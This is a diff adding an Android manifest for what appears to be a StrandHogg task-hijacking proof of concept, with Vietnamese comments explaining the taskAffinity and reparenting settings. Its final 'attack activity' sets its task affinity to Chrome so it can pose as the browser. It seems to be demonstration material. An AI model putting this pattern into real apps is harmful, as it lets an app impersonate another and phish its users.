@@ -1,0 +1,55 @@
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    xmlns:tools="http://schemas.android.com/tools">
+
+    <application
+        android:allowBackup="true"
+        android:dataExtractionRules="@xml/data_extraction_rules"
+        android:fullBackupContent="@xml/backup_rules"
+        android:icon="@mipmap/ic_launcher"
+        android:label="@string/app_name"
+        android:roundIcon="@mipmap/ic_launcher_round"
+        android:supportsRtl="true"
+        android:theme="@style/Theme.PoC_StrandHogg">
+        <activity
+            android:name=".MainActivity"
+            android:exported="true"
+            android:label="@string/app_name"
+            android:theme="@style/Theme.PoC_StrandHogg">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+
+        <!-- Cách 1: Kết hợp với launchMode="singleTask" để tạo Task mới -->
+        <activity
+            android:name=".SecondActivity"
+            android:exported="true"
+            android:launchMode="singleTask"
+            android:taskAffinity="com.demo.newtask"
+            android:label="Second Activity (New Task)" />
+
+        <!-- Cách 2: Kết hợp với allowTaskReparenting="true" -->
+        <activity
+            android:name=".ReparentActivity"
+            android:exported="true"
+            android:allowTaskReparenting="true"
+            android:taskAffinity="com.demo.newtask"
+            android:label="Reparent Activity" />
+
+        <!-- Attack activity, ở đây quan trọng nhất là phải khai báo dòng android:taskAffinity="target app" -->
+        <activity
+            android:name=".Message"
+            android:label="Message"
+            android:exported="true"
+            android:launchMode="singleTask"
+            android:allowTaskReparenting="true"
+            android:icon="@drawable/doge_icon"
+            android:taskAffinity="com.android.chrome"
+            />
+
+    </application>
+
+</manifest>
